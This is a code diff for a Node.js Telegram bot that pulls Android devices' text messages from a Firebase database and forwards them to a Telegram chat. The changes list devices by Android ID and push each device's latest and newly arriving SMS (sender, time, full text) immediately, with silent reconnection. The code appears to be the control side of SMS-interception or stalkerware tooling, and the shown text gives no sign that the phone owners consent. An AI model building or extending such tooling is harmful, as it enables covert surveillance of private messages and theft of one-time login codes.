@@ -1,6 +1,6 @@
 /**
  * Device Monitor Bot - Real-time Firebase to Telegram
- * FIXED VERSION - No authorization, proper URL handling
+ * FIXED VERSION - Shows Android ID + Monitor shows latest SMS immediately
  */
 
 const { Telegraf, Markup } = require('telegraf');
@@ -130,7 +130,9 @@ async function fetchAndShowDevices(ctx) {
       });
       
       const statusEmoji = isOnline ? '🟢' : '🔴';
-      const buttonText = `${index}. ${statusEmoji} ${deviceName}`;
+      // FIX 1: Show Android ID (deviceId) instead of deviceName
+      const shortId = deviceId.length > 12 ? deviceId.substring(0, 12) + '...' : deviceId;
+      const buttonText = `${index}. ${statusEmoji} ${shortId}`;
       
       buttons.push([Markup.button.callback(buttonText, `select_${deviceId}`)]);
       index++;
@@ -138,7 +140,7 @@ async function fetchAndShowDevices(ctx) {
     
     buttons.push([Markup.button.callback('🔄 Refresh', 'refresh_devices')]);
     
-    await ctx.reply('📱 *Select a device:*', {
+    await ctx.reply('📱 *Select a device (Android ID):*', {
       parse_mode: 'Markdown',
       ...Markup.inlineKeyboard(buttons)
     });
@@ -170,8 +172,9 @@ async function showDeviceDetails(ctx, deviceId, edit = false) {
     const isOnline = String(userData.status).toLowerCase() === 'online';
     const smsCount = userSms ? Object.keys(userSms).length : 0;
     
+    // FIX: Show Android ID prominently
     const msg = [
-      `📱 *${deviceId}*`,
+      `📱 *Android ID: ${deviceId}*`,
       `Status: ${isOnline ? '🟢 ONLINE' : '🔴 OFFLINE'}`,
       `Name: ${userList?.d_name || 'Unknown'}`,
       `Battery: ${userData.battery || '?'}%`,
@@ -237,20 +240,59 @@ bot.action(/start_monitor_(.+)/, async (ctx) => {
   saveSession();
   await ctx.answerCbQuery('Starting...');
   
-  await ctx.reply('📡 *Monitoring started!*\nNew SMS will appear here.', { parse_mode: 'Markdown' });
-  startRealtimeMonitoring(ctx.chat.id, deviceId);
+  // FIX 2: Show latest SMS first, then start monitoring
+  await ctx.reply('📡 *Starting monitoring...*', { parse_mode: 'Markdown' });
+  await startRealtimeMonitoring(ctx.chat.id, deviceId);
 });
 
-function startRealtimeMonitoring(chatId, deviceId) {
+async function startRealtimeMonitoring(chatId, deviceId) {
   monitoringSession = { chatId, deviceId, startedAt: Date.now() };
   
+  // FIX 2: First fetch and show the latest SMS immediately
+  try {
+    const res = await fetch(buildUrl(`user_sms/${deviceId}`));
+    const smsData = await res.json();
+    
+    if (smsData && Object.keys(smsData).length > 0) {
+      const smsList = Object.entries(smsData)
+        .map(([id, data]) => ({ id, ...data }))
+        .sort((a, b) => (b.timestamp || 0) - (a.timestamp || 0));
+      
+      if (smsList.length > 0) {
+        const latest = smsList[0];
+        lastSmsTimestamp = latest.timestamp || 0;
+        saveSession();
+        
+        // Show the latest message immediately
+        const msg = [
+          '📌 *LATEST SMS (Current):*',
+          `From: ${latest.sender || 'Unknown'}`,
+          `Time: ${latest.date || new Date(latest.timestamp).toLocaleString()}`,
+          `Message: ${latest.body || 'No content'}`,
+          '',
+          '🔴 *Now monitoring for new messages...*'
+        ].join('\n');
+        
+        await bot.telegram.sendMessage(chatId, msg, { parse_mode: 'Markdown' });
+      } else {
+        await bot.telegram.sendMessage(chatId, '📡 *Monitoring started!*\nWaiting for new SMS...', { parse_mode: 'Markdown' });
+      }
+    } else {
+      await bot.telegram.sendMessage(chatId, '📡 *Monitoring started!*\nNo existing SMS. Waiting for new messages...', { parse_mode: 'Markdown' });
+    }
+  } catch (error) {
+    console.error('Error fetching initial SMS:', error);
+    await bot.telegram.sendMessage(chatId, '📡 *Monitoring started!*\nWaiting for new SMS...', { parse_mode: 'Markdown' });
+  }
+  
+  // Now start SSE for real-time updates
   const streamUrl = buildStreamUrl(`user_sms/${deviceId}`);
   console.log('Connecting to:', streamUrl);
   
   eventSource = new EventSource(streamUrl);
   
   eventSource.onopen = () => {
-    bot.telegram.sendMessage(chatId, '🟢 Connected! Waiting for new SMS...', { parse_mode: 'Markdown' });
+    console.log('SSE Connection opened');
   };
   
   eventSource.onmessage = (event) => {
@@ -262,12 +304,13 @@ function startRealtimeMonitoring(chatId, deviceId) {
         if (!sms || typeof sms !== 'object') return;
         const ts = sms.timestamp || 0;
         
+        // Only show if newer than last timestamp
         if (ts > lastSmsTimestamp) {
           lastSmsTimestamp = ts;
           saveSession();
           
           const msg = [
-            '🆕 *NEW SMS!*',
+            '🆕 *NEW SMS RECEIVED!*',
             `From: ${sms.sender || 'Unknown'}`,
             `Time: ${sms.date || new Date(ts).toLocaleString()}`,
             `Message: ${sms.body || 'No content'}`
@@ -283,9 +326,11 @@ function startRealtimeMonitoring(chatId, deviceId) {
   
   eventSource.onerror = (err) => {
     console.error('Stream error:', err);
-    bot.telegram.sendMessage(chatId, '⚠️ Reconnecting...').catch(() => {});
+    // Don't spam "reconnecting" message - just log it and reconnect silently
+    eventSource.close();
     setTimeout(() => {
       if (monitoringSession?.deviceId === deviceId) {
+        console.log('Reconnecting SSE...');
         startRealtimeMonitoring(chatId, deviceId);
       }
     }, 5000);
@@ -319,7 +364,7 @@ bot.command('refresh', async (ctx) => {
 bot.command('monitor', async (ctx) => {
   if (!currentDeviceId) return ctx.reply('Use /devices first.');
   await showDeviceDetails(ctx, currentDeviceId);
-  startRealtimeMonitoring(ctx.chat.id, currentDeviceId);
+  await startRealtimeMonitoring(ctx.chat.id, currentDeviceId);
 });
 
 bot.action('refresh_devices', async (ctx) => {
